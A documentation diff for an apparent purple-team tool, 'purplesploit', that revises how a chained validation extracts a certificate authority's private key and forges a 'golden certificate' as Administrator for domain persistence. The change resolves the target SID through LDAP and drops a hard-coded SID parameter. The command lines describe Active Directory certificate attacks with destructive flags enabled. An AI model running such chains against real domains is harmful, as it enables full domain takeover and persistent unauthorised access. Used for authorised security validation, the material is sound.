@@ -14,9 +14,11 @@ purplesploit validate run CA-KEY-BACKUP \
   --output ./validation-run --yes --allow-destructive
 ```
 
-To use the key in the same operator command, select a principal SID and
-ticket-backed access target. The engine passes the private CA bundle directly
-between the two modules. It does not require a `--ca-pfx-file` export.
+To use the key in the same operator command, select a principal and
+ticket-backed access target. The engine resolves that principal's SID with a
+bounded LDAP read and passes the private CA bundle directly between the two
+modules. An operator can still supply `GOLDEN-CERT.user_sid` when the directory
+read is unavailable. The chain does not require a `--ca-pfx-file` export.
 
 ```sh
 purplesploit validate chain \
@@ -26,7 +28,6 @@ purplesploit validate chain \
   --param 'CA-KEY-BACKUP.ca_config=CAHOST\Example-CA' \
   --map GOLDEN-CERT=198.51.100.10 \
   --param 'GOLDEN-CERT.forged_user=Administrator' \
-  --param 'GOLDEN-CERT.user_sid=S-1-5-21-100-200-300-500' \
   --goal S_persistence --output ./validation-run \
   --yes --allow-destructive
 ```
